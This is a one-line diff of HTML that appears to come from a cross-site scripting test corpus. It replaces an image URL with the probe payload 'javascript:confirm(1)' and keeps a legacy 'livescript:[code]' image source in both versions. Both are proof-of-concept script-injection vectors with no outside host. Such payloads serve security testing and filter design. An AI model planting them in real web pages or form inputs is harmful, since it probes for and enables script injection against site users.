@@ -1,1 +1,1 @@
-<img border="0" src="https://seken.co.id/assets/uploads/post/Monkey-de-Luffy-One-Piece-81.jpg" width="50" height="50"><IMG SRC="livescript:[code]">
+<img border="0" src="javascript:confirm(1)" width="50" height="50"><IMG SRC="livescript:[code]">
